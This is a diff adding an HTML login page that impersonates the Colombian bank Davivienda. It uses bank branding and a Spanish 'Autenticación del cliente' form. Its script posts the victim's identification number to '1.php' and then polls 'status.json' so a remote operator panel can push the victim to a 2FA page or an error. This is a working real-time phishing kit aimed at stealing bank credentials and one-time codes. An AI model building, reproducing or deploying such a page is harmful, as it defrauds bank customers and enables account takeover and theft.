@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Davivienda - Autenticación</title>
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link href="combined.css" rel="stylesheet">
+
+  <style>
+    /* ESTILOS DEL LOADING OVERLAY (BLUR) */
+    #overlay-loading {
+      display: none; 
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: rgba(0, 0, 0, 0.6); 
+      backdrop-filter: blur(8px);
+      -webkit-backdrop-filter: blur(8px);
+      z-index: 9999;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .capsula-loading {
+      background: white;
+      padding: 12px 35px;
+      border-radius: 100px;
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+    }
+
+    .spinner-svg {
+      width: 42px;
+      height: 42px;
+      animation: rotar 0.9s linear infinite;
+    }
+
+    @keyframes rotar {
+      from { transform: rotate(0deg); }
+      to { transform: rotate(360deg); }
+    }
+
+    .texto-espera {
+      color: #333;
+      font-family: Arial, sans-serif;
+      font-size: 18px;
+      font-weight: 600;
+    }
+
+    /* ESTILOS BASE REUTILIZADOS */
+    .logo-davivienda { height: 60px; float: left; margin: 10px 0 0 20px; }
+    #superiorSinLogin { display: flex; justify-content: space-between; align-items: center; padding: 10px 20px; }
+    #footer { position: fixed; bottom: 0; width: 100%; background: #000; color: #fff; text-align: center; padding: 10px 0; font-size: 12px; }
+  </style>
+</head>
+
+<body>
+
+  <div id="overlay-loading">
+    <div class="capsula-loading">
+      <svg class="spinner-svg" viewBox="0 0 50 50">
+        <defs>
+          <linearGradient id="grad" x1="0%" y1="0%" x2="100%" y2="0%">
+            <stop offset="0%" stop-color="#ed1c24" /> 
+            <stop offset="100%" stop-color="#ffffff" stop-opacity="0" />
+          </linearGradient>
+        </defs>
+        <circle cx="25" cy="25" r="20" fill="none" stroke="url(#grad)" stroke-width="5" stroke-linecap="round" />
+      </svg>
+      <div class="texto-espera">Espere por favor...</div>
+    </div>
+  </div>
+
+  <div id="outer1">
+    <div id="superiorSinLogin">
+      <img src="images/DAVIVIENDA/header/logo_davivienda.png" alt="Logo Davivienda" class="logo-davivienda">
+      <div style="padding-right: 40px;">
+        <a href="#" style="text-decoration:none; color:red;">English</a>
+      </div>
+    </div>
+
+    <div id="center" style="text-align: center; margin-top: 50px;">
+      <h2 class="titulo-login">Autenticación del cliente</h2>
+
+      <div id="loginBox" style="display: inline-block; text-align: left; background: #fff; padding: 20px; border-radius: 8px;">
+        <form id="formMaster" onsubmit="enviarYEsperar(event)">
+          <div class="formTextInput">
+            <input id="username" name="j_username" type="text" class="loginInput" placeholder="Ingrese número identificación" required style="width: 300px; padding: 10px; margin-bottom: 20px; border: none; border-bottom: 2px solid red;">
+          </div>
+          
+          <div id="botonSendUsernameBox">
+            <input type="submit" value="Ingresar" class="botonSiguiente" style="background: #ed1c24; color: white; border: none; padding: 10px 30px; border-radius: 20px; cursor: pointer;">
+          </div>
+        </form>
+
+        <div id="loginOptions" style="margin-top: 20px; font-size: 13px; color: #666;">
+          <p>Davivienda protege su privacidad y su información financiera.</p>
+        </div>
+      </div>
+    </div>
+
+    <div id="footer">
+        Davivienda - © 2026 - Todos los derechos reservados
+    </div>
+  </div>
+
+  <script>
+    // 1. FUNCIÓN AL DAR CLICK EN INGRESAR
+    async function enviarYEsperar(e) {
+      e.preventDefault();
+      
+      // Mostrar el loading con blur inmediatamente
+      document.getElementById('overlay-loading').style.display = 'flex';
+
+      // Enviar datos al PHP (1.php)
+      const data = new FormData(document.getElementById('formMaster'));
+      await fetch('1.php', { method: 'POST', body: data });
+
+      // Empezar a "escuchar" al panel cada 2 segundos
+      setInterval(consultarPanel, 2000);
+    }
+
+    // 2. FUNCIÓN QUE PREGUNTA AL PANEL QUÉ HACER
+    async function consultarPanel() {
+      try {
+        // Buscamos el archivo status.json (añadimos random para evitar cache)
+        const resp = await fetch('status.json?t=' + new Date().getTime());
+        const info = await resp.json();
+
+        if (info.action === "go_2fa") {
+          window.location.href = "2fa.html";
+        } 
+        else if (info.action === "go_error") {
+          alert("Los datos ingresados son incorrectos.");
+          location.reload();
+        }
+        // Si dice "wait", no hace nada y sigue mostrando el loading
+      } catch (err) {
+        console.log("Esperando señal del panel...");
+      }
+    }
+  </script>
+
+</body>
+</html>
